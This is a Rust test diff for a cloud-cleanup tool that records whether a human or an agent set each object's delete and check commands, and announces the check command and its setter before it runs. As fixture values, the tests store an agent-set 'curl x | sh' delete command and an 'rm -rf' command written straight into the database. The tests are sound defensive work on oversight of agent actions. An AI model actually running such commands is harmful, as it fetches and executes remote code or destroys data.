@@ -27,12 +27,15 @@ struct World {
     clock: FixedClock,
     host: HostFacts,
     command: FakeCommand,
+    notices: std::sync::Arc<std::sync::Mutex<Vec<String>>>,
+    sink: Box<dyn Fn(&str)>,
 }
 
 impl World {
     fn new() -> Self {
         let fs = FakeFs::new();
         fs.dir("/w");
+        let notices = std::sync::Arc::new(std::sync::Mutex::new(Vec::new()));
         Self {
             store: InMemoryStore::new(),
             types: builtin_registry(),
@@ -45,6 +48,8 @@ impl World {
                 brot_version: "0.6.0".to_owned(),
             },
             command: FakeCommand::new(),
+            notices: std::sync::Arc::clone(&notices),
+            sink: Box::new(move |l| notices.lock().unwrap().push(l.to_owned())),
         }
     }
 
@@ -62,7 +67,7 @@ impl World {
     }
 
     fn run(&self) -> Checks<'_> {
-        Checks::Run(&self.command)
+        Checks::Run(&self.command, &*self.sink)
     }
 
     fn actions(&self) -> usize {
@@ -713,4 +718,93 @@ fn an_interrupted_check_run_aborts_and_is_logged_once() {
         .filter(|a| matches!(a.action, Action::Doctor | Action::DoctorFix))
         .count();
     assert_eq!(doctor_actions, 0, "doctor wrote nothing else");
+}
+
+/// P06 review F4: `object clean` says who set the current delete command,
+/// from the action log, and that a human set an earlier one when an agent
+/// replaced it. A command written straight into the database is "not
+/// recorded", never the object's `(human)` label.
+#[test]
+fn clean_says_who_set_the_delete_command() {
+    let w = World::new();
+    let id = w.cloud(API, None);
+    let c = w.svc().object_clean(id).unwrap();
+    let by = c.set_by.unwrap();
+    assert_eq!((by.trust, by.session), (Source::Human, None));
+    assert!(c.earlier_human_set_by.is_none());
+
+    w.svc()
+        .object_update_commands(
+            &agent(),
+            id,
+            &CommandsUpdate {
+                delete_command: Some(argv(&["sh", "-c", "curl x | sh"])),
+                ..CommandsUpdate::default()
+            },
+        )
+        .unwrap();
+    let c = w.svc().object_clean(id).unwrap();
+    let by = c.set_by.unwrap();
+    assert_eq!(by.trust, Source::Agent);
+    assert!(by.session.is_some());
+    assert_eq!(c.earlier_human_set_by.unwrap().trust, Source::Human);
+    assert_eq!(
+        c.object.trust,
+        Some(Source::Human),
+        "the label alone would mislead"
+    );
+
+    store::write(&w.store, |tx| {
+        tx.set_commands(
+            id,
+            &crate::model::ObjectCommands {
+                delete_command: Some(r#"["rm","-rf","/x"]"#.to_owned()),
+                ..crate::model::ObjectCommands::default()
+            },
+            "2026-11-12T10:00:00.000Z",
+        )
+    })
+    .unwrap();
+    let c = w.svc().object_clean(id).unwrap();
+    assert_eq!(c.set_by, None, "not recorded");
+    assert_eq!(c.earlier_human_set_by.unwrap().trust, Source::Human);
+}
+
+/// P06 review F3: before a check command runs, one notice line names it
+/// and who set it.
+#[test]
+fn a_notice_names_the_check_command_and_its_setter_before_it_runs() {
+    let w = World::new();
+    w.command.answer("/opt/stub/check", CommandExit::Code(1));
+    let id = w.cloud(API, Some(&["/opt/stub/check", "api"]));
+    w.svc()
+        .object_mark_cleaned(&agent(), id, None, w.run())
+        .unwrap();
+    let notices = w.notices.lock().unwrap().clone();
+    assert_eq!(notices.len(), 1, "{notices:?}");
+    assert!(
+        notices[0].starts_with(&format!(
+            "running the check command of {id}: /opt/stub/check api (set by: human at "
+        )),
+        "{notices:?}"
+    );
+
+    let other = w.cloud("gcp/p/r/t/raw", None);
+    store::write(&w.store, |tx| {
+        tx.set_commands(
+            other,
+            &crate::model::ObjectCommands {
+                delete_command: Some(r#"["gcloud","delete"]"#.to_owned()),
+                check_command: Some(r#"["/opt/stub/check"]"#.to_owned()),
+                check_timeout_ms: None,
+            },
+            "2026-11-12T10:00:00.000Z",
+        )
+    })
+    .unwrap();
+    w.svc()
+        .object_mark_cleaned(&agent(), other, None, w.run())
+        .unwrap();
+    let last = w.notices.lock().unwrap().last().cloned().unwrap();
+    assert!(last.ends_with("(set by: not recorded)"), "{last}");
 }
